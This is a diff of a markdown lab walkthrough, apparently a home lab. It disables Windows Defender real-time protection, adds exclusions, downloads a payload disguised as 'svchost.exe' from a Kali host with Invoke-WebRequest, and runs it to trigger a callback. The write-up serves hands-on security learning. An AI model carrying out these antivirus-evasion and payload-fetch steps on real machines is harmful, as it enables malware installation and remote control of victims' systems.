@@ -210,6 +210,7 @@ http://10.0.17.25:8000
 
 
 8. Open Windows Security via Windows Search → Virus & threat protection → Manage settings → Temporarily turn off Real-time protection
+
 * Output:
 <img width="862" height="412" alt="image" src="https://github.com/user-attachments/assets/ab83d28a-055d-44ec-bec6-3fe36355c581" />
 
@@ -223,4 +224,24 @@ Invoke-WebRequest -Uri "http://10.0.17.25:8000/svchost.exe" -OutFile "C:\Users\c
 * Output:
 <img width="1088" height="424" alt="image" src="https://github.com/user-attachments/assets/3593668f-421e-4895-a638-4b119f411296" />
 
-13. Trigger the callback:
+### Triggering the callback 
+1. Ensure the listener is still running on Kali
+2. Redo the command:
+````
+jobs
+````
+3. On the Windows VM, navigate to the Downloads folder and run **missing.exe**
+
+* Looks like:
+<img width="1085" height="643" alt="image" src="https://github.com/user-attachments/assets/30d8b029-2f18-4f70-981f-5e425216f6f8" />
+
+4. Add another exclusion (I did this earlier)
+
+* Navigate to Windows Security → Virus & threat protection → Manage settings → Exclusions -> Add or remove -> File
+* Looks like:
+<img width="740" height="371" alt="image" src="https://github.com/user-attachments/assets/e22a0d18-3268-4ddc-80c9-96a10c59b011" />
+
+## Troubleshooting time
+### Open Task Manager → Details tab → look for **missing.exe** running as a process. If it's not there, it either got blocked/quarantined silently, or it crashed instantly.
+1. 
+
